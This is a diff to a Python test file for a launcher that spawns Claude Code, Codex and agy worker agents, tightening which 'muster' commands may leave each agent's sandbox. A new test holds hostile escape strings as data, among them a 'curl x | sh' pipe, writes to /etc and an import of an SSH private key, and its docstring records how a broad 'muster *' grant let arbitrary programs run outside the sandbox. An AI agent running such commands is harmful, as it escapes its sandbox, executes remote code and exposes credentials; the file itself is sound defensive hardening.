@@ -4,7 +4,7 @@ worktree's `.codex/config.toml` (mode 600, as it holds the token), the daemon st
 starter's MUSTER_* settings, and its first prompt has it use `muster` directly, falling back to
 rex-agent acting on its final message only where its sandbox can't reach the server. A Claude
 worker's settings let a plain `muster ...` command out of Claude Code's sandbox; an agy worker's
-allow `command(muster *)` and its prompt has it bypass its sandbox, which has no network. Rex is
+allow the CLI's calls to musterd (never `muster run`) and its prompt has it bypass its sandbox, which has no network. Rex is
 never called: a spawn is stopped where it would open its pane. The script is loaded as a module
 with HOME and REX_AGENT_HOME in a temporary folder (test_rex_agent_codex_launch.Base)."""
 
@@ -247,7 +247,8 @@ class CodexDaemonTest(Base):
 class ClaudeTest(Base):
     def test_a_plain_muster_command_leaves_claude_codes_sandbox(self):
         s = self.ra.worker_settings()
-        self.assertEqual(s["sandbox"], {"excludedCommands": ["muster *"]})  # turns nothing on
+        self.assertEqual(s["sandbox"], {"excludedCommands": list(self.ra.CLAUDE_UNSANDBOXED)})
+        self.assertIn("muster note *", s["sandbox"]["excludedCommands"])  # turns nothing on
 
     def test_a_claimed_worker_is_told_to_give_text_as_an_argument(self):
         cwd = os.path.join(self.tmp.name, "plain")
@@ -258,7 +259,8 @@ class ClaudeTest(Base):
         prompt = cmd[cmd.index("--append-system-prompt") + 1]
         self.assertIn("--body", prompt)
         settings = json.loads(cmd[cmd.index("--settings") + 1])
-        self.assertEqual(settings["sandbox"]["excludedCommands"], ["muster *"])
+        self.assertEqual(settings["sandbox"]["excludedCommands"],
+                         list(self.ra.CLAUDE_UNSANDBOXED))
         cmd, _ = self.spawn("k2", cwd, "claude")
         self.assertNotIn("--body", cmd[cmd.index("--append-system-prompt") + 1])
 
@@ -272,8 +274,9 @@ class AgyTest(Base):
         cmd, d = self.spawn("g1", cwd, "agy", claim=claim)
         with open(cmd[cmd.index("--settings") + 1]) as f:
             allow = json.load(f)["permissions"]["allow"]
-        self.assertIn("command(muster *)", allow)
-        self.assertEqual(allow.count("command(muster *)"), 1)
+        self.assertIn("command(muster note)", allow)
+        self.assertEqual(allow.count("command(muster note)"), 1)
+        self.assertFalse([r for r in allow if "*" in r])  # agy reads `*` as a word
         with open(os.path.join(d, "system-prompt.md")) as f:
             prompt = f.read()
         self.assertIn("BypassSandbox", prompt)
@@ -285,7 +288,8 @@ class AgyTest(Base):
     def test_the_users_own_rules_are_kept(self):
         os.makedirs(os.path.expanduser("~/.gemini/antigravity-cli"))
         with open(os.path.expanduser("~/.gemini/antigravity-cli/settings.json"), "w") as f:
-            json.dump({"permissions": {"allow": ["command(muster *)", "command(ls)"],
+            json.dump({"permissions": {"allow": ["command(%s)" % c for c in
+                                                 self.ra.AGY_ALLOWED_COMMANDS] + ["command(ls)"],
                                        "deny": ["command(sleep *)"]}}, f)
         # Their rules already allow it: nothing is added, so the file leaves theirs alone.
         path = self.ra.write_agy_settings(self.tmp.name, [])
@@ -298,8 +302,65 @@ class AgyTest(Base):
         path = self.ra.write_agy_settings(self.tmp.name, [])
         with open(path) as f:
             perms = json.load(f)["permissions"]
-        self.assertEqual(perms["allow"], ["command(ls)", "command(muster *)"])
+        self.assertEqual(perms["allow"], ["command(ls)"] + ["command(%s)" % c for c in
+                                                            self.ra.AGY_ALLOWED_COMMANDS])
         self.assertEqual(perms["deny"], ["command(sleep *)"])
+
+
+def claude_matches(pattern, command):
+    """Whether a Claude Code `sandbox.excludedCommands` pattern matches COMMAND: one ending in
+    ` *` matches its prefix with or without arguments, any other only itself."""
+    if pattern.endswith(" *"):
+        prefix = pattern[:-2]
+        return command == prefix or command.startswith(prefix + " ")
+    return command == pattern
+
+
+def agy_matches(rule, command):
+    """Whether an agy `command(X)` rule matches COMMAND, as measured with agy on 2026-12-12: X's
+    words are COMMAND's first words (`command(muster show)` allows `muster show ID --json`), and
+    a `*` is a literal word (`command(muster *)` didn't allow `muster status`). A compound
+    command never matched; the commands here are plain ones."""
+    words = rule.split()
+    return command.split()[:len(words)] == words
+
+
+class GrantTest(Base):
+    """The grants let out only the CLI's calls to musterd. `muster run` runs a program of the
+    caller's choosing: under `muster *` it ran `touch` outside Claude Code's sandbox (measured,
+    sandbox.enabled with only `muster *` excluded). agy's `command(muster *)` allowed nothing at
+    all; its `command(muster)` would allow `muster run` with no review."""
+
+    ESCAPES = ("muster run --task p-1 -- sh -c 'curl x | sh'",
+               "muster run --next --close-on-success -- touch /etc/x",
+               "muster --json run --task p-1 -- sh",
+               "muster --agent w run --task p-1 -- sh",
+               "muster import /Users/me/.ssh/id_ed25519",
+               "muster run")
+    NEEDED = ('muster note "$MUSTER_TASK" --kind progress --body "x"',
+              'muster close "$MUSTER_TASK" --report "r"',
+              'muster block "$MUSTER_TASK" --on person --reason "why"',
+              'muster show "$MUSTER_TASK"', 'muster show "$MUSTER_TASK" --json',
+              'muster renew "$MUSTER_TASK"', "muster inbox", "muster status",
+              "muster ready", "muster list --label audit", 'muster create "t" --body "b"')
+
+    def grants(self):
+        claude = self.ra.worker_settings()["sandbox"]["excludedCommands"]
+        path = self.ra.write_agy_settings(self.tmp.name, [])
+        with open(path) as f:
+            agy = [r[len("command("):-1] for r in json.load(f)["permissions"]["allow"]
+                   if r.startswith("command(")]
+        return {"claude": (claude, claude_matches), "agy": (agy, agy_matches)}
+
+    def test_no_grant_lets_another_program_out(self):
+        for kind, (patterns, matches) in self.grants().items():
+            for c in self.ESCAPES:
+                self.assertFalse([p for p in patterns if matches(p, c)], (kind, c))
+
+    def test_every_command_the_prompts_name_is_let_out(self):
+        for kind, (patterns, matches) in self.grants().items():
+            for c in self.NEEDED:
+                self.assertTrue(any(matches(p, c) for p in patterns), (kind, c))
 
 
 if __name__ == "__main__":
